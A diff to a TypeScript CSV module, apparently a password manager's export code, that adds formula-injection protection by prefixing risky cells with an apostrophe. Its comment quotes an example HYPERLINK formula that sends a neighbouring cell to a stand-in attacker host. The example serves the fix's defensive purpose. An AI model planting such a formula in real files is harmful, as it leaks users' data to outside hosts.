@@ -78,8 +78,22 @@ export function parseCsv(input: string): string[][] {
 }
 
 function escapeField(value: string): string {
-  if (/[",\r\n]/.test(value)) return `"${value.replace(/"/g, '""')}"`
+  if (/[",\r\n\t]/.test(value)) return `"${value.replace(/"/g, '""')}"`
   return value
+}
+
+/**
+ * Spreadsheet formula injection. Excel, Sheets and Numbers evaluate a cell
+ * that starts with = + - or @ (and some treat a leading tab or carriage return
+ * as "what follows is a formula"), quoted or not. A title or note such as
+ * `=HYPERLINK("https://evil.example/?"&C2,"open")` would run when the export is
+ * opened in a spreadsheet and could send neighbouring cells away. A leading
+ * apostrophe makes the cell literal text. Apply it to free-text columns only:
+ * passwords, usernames, URLs and TOTP secrets must stay byte-exact so another
+ * password manager imports them unchanged.
+ */
+export function guardFormula(value: string): string {
+  return /^[=+\-@\t\r]/.test(value) ? `'${value}` : value
 }
 
 export function stringifyCsv(rows: readonly (readonly string[])[]): string {
